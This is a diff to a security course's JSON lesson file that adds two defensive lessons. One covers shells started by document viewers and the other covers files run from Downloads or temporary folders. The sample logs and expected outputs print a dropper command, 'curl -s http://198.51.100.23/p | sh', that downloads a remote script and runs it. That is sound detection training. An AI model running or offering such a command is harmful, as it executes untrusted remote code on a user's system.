@@ -198,13 +198,15 @@
   },
   {
    "id": "M8",
-   "title": "Automated and AI-driven activity",
+   "title": "Execution: malicious files, agents and automation",
    "level": "Advanced",
    "prerequisites": [
     "M4",
     "M6"
    ],
    "objectives": [
+    "Recognise code started by a browser, a viewer or a mail client",
+    "Spot files run straight from Downloads or a temporary folder",
     "Recognise agents running without their confirmations",
     "Find AI API keys and endpoints embedded in downloaded files"
    ],
@@ -212,6 +214,8 @@
     "AI coding agents and scripts act at machine speed. Run with their confirmations disabled, they can change a system faster than a person can watch; malware increasingly calls AI APIs or carries stolen keys. The defence is visibility: which program, which flags, which endpoint."
    ],
    "lessons": [
+    "cs-lin-036",
+    "cs-lin-037",
     "cs-lin-026",
     "cs-lin-033"
    ],
@@ -2122,6 +2126,132 @@
    "malicious": [
     "Downloaded programs with a key you did not create",
     "Scripts that pass model output to a shell (subprocess, os.system, eval)"
+   ]
+  },
+  "cs-lin-036": {
+   "objectives": [
+    "Explain why a shell started by a browser or document viewer is a red flag",
+    "Find what the shell ran and what the application had opened"
+   ],
+   "concept": "Browsers, PDF and image viewers, office suites and mail clients handle content written by strangers. They have no reason to start a command shell: when one does, either a vulnerability in the application was exploited (T1203) or the user was tricked into letting a document run a command (T1204.002, e.g. a macro or a malicious .desktop link). CyberShield's behaviour monitor sees every program started in a login session (auditd, key cs_exec), looks up its parent, and writes a SHELL_FROM_CONTENT_APP line when the parent is one of these applications. Helpers that applications legitimately run through shell scripts installed by packages (xdg-open, scripts under /usr/lib or /usr/share) are excluded.",
+   "sample": "2026-12-09T14:02:11.330Z oem cybershield-behaviour: SHELL_FROM_CONTENT_APP app=xreader pid=8812 ppid=8790 parent=\"/usr/bin/xreader\" exe=\"/usr/bin/dash\" cmd=\"sh -c curl -s http://198.51.100.23/p | sh\"",
+   "fields": [
+    [
+     "SHELL_FROM_CONTENT_APP",
+     "the behaviour seen"
+    ],
+    [
+     "app=xreader",
+     "the application that started the shell (here Linux Mint's document viewer)"
+    ],
+    [
+     "parent=",
+     "its program file"
+    ],
+    [
+     "exe=\"/usr/bin/dash\"",
+     "the shell (sh is dash on Debian/Ubuntu/Mint)"
+    ],
+    [
+     "cmd=",
+     "what the shell was asked to run: here download a script and run it"
+    ],
+    [
+     "pid=8812 ppid=8790",
+     "the shell and the application's process ids, to follow in the process tree"
+    ]
+   ],
+   "walkthrough": [
+    {
+     "title": "Every shell started by an application",
+     "cmd": "sudo grep SHELL_FROM_CONTENT_APP /var/log/cybershield/behaviour.log | tail -5",
+     "expect": "... app=xreader ... exe=\"/usr/bin/dash\" cmd=\"sh -c curl -s http://198.51.100.23/p | sh\"",
+     "interpret": "cmd= tells you the intent; a download piped to a shell is a dropper."
+    },
+    {
+     "title": "What did the application have open",
+     "cmd": "ls -lt ~/Downloads | head -5; ps -o pid,lstart,cmd -p 8790",
+     "expect": "-rw-r--r-- 1 mint mint 183201 Dec  9 14:01 invoice-december.pdf\n  PID STARTED                  CMD\n 8790 Wed Dec  9 14:01:58 2026 xreader /home/mint/Downloads/invoice-december.pdf",
+     "interpret": "The document opened seconds before the shell is the prime suspect: keep it (quarantine), do not open it again."
+    },
+    {
+     "title": "What else ran in that session",
+     "cmd": "sudo ausearch -k cs_exec -i --start recent | grep proctitle | tail -15",
+     "expect": "proctitle=sh -c curl -s http://198.51.100.23/p | sh\nproctitle=curl -s http://198.51.100.23/p",
+     "interpret": "Follow the chain: what the downloaded script started, which connections it made (OpenSnitch, cs-lin-027/028)."
+    }
+   ],
+   "benign": [
+    "An extension, plugin or macro you installed on purpose that runs local commands",
+    "Very old applications that open links through a custom shell script (check the script's path)"
+   ],
+   "malicious": [
+    "A shell from a PDF viewer, an office document or the mail client after opening an attachment",
+    "cmd= downloading, decoding or running something from /tmp or Downloads",
+    "Followed by network connections or new persistence"
+   ]
+  },
+  "cs-lin-037": {
+   "objectives": [
+    "Recognise files run straight from where they were downloaded",
+    "Check a file safely before running it again"
+   ],
+   "concept": "Software is normally installed (by a package manager, into /usr or /opt) before it runs. Droppers, downloaded tools and LLM-enabled malware are run straight from where they landed: Downloads, /tmp, /var/tmp or /dev/shm (a memory filesystem that leaves nothing on disk after a reboot). The behaviour monitor writes EXEC_FROM_DOWNLOAD when the program, or the script given to an interpreter (python3 file.py, sh file.sh), lives in a temporary folder, or in Downloads and arrived less than an hour before. It is recorded with a medium score (6.0), below the default queue threshold, because developers and installers do this legitimately too: its value is in the evidence trail and in correlation with other detections.",
+   "sample": "2026-12-09T14:05:40.120Z oem cybershield-behaviour: EXEC_FROM_DOWNLOAD path=\"/home/mint/Downloads/ImageGenPro.py\" where=downloads age=45s pid=7200 ppid=7100 parent=\"/usr/bin/bash\" exe=\"/usr/bin/python3.12\" cmd=\"python3 /home/mint/Downloads/ImageGenPro.py\"",
+   "fields": [
+    [
+     "EXEC_FROM_DOWNLOAD",
+     "the behaviour seen"
+    ],
+    [
+     "path=",
+     "the file that was run (the script, when an interpreter ran it)"
+    ],
+    [
+     "where=downloads",
+     "downloads (recent) or temporary"
+    ],
+    [
+     "age=45s",
+     "how long after it arrived (its modification time)"
+    ],
+    [
+     "exe=",
+     "the program actually started (the interpreter for scripts)"
+    ],
+    [
+     "cmd=",
+     "the full command line"
+    ]
+   ],
+   "walkthrough": [
+    {
+     "title": "Look at the file without running it",
+     "cmd": "sha256sum /home/mint/Downloads/ImageGenPro.py; file /home/mint/Downloads/ImageGenPro.py",
+     "expect": "4e1f0a9c... /home/mint/Downloads/ImageGenPro.py\n/home/mint/Downloads/ImageGenPro.py: Python script, ASCII text executable",
+     "interpret": "Hash for reputation lookups; type to know how it runs."
+    },
+    {
+     "title": "Where did it come from",
+     "cmd": "getfattr -n user.xdg.origin.url /home/mint/Downloads/ImageGenPro.py 2>/dev/null",
+     "expect": "# file: home/mint/Downloads/ImageGenPro.py\nuser.xdg.origin.url=\"https://forum.example/attach/ImageGenPro.py\"",
+     "interpret": "Firefox and Chrome record the download URL in an extended attribute on Linux, when the filesystem supports it."
+    },
+    {
+     "title": "Contain it if in doubt",
+     "cmd": "sudo cybershield --quarantine /home/mint/Downloads/ImageGenPro.py --reason 'run from Downloads 45 s after download'",
+     "expect": "[OK] /home/mint/Downloads/ImageGenPro.py moved to quarantine Q-20261209-140700-4e1f0a9c ...",
+     "interpret": "The quarantine keeps it intact and hashed for analysis, and can restore it."
+    }
+   ],
+   "benign": [
+    "An installer or AppImage you downloaded and ran on purpose",
+    "Build and test tools running scripts from /tmp"
+   ],
+   "malicious": [
+    "Hidden files or folders in /tmp or /dev/shm",
+    "Files with AI indicators (cs-lin-033) or followed by credential reads (cs-lin-024) and connections (cs-lin-027)",
+    "Run by a document viewer or browser (cs-lin-036)"
    ]
   }
  }
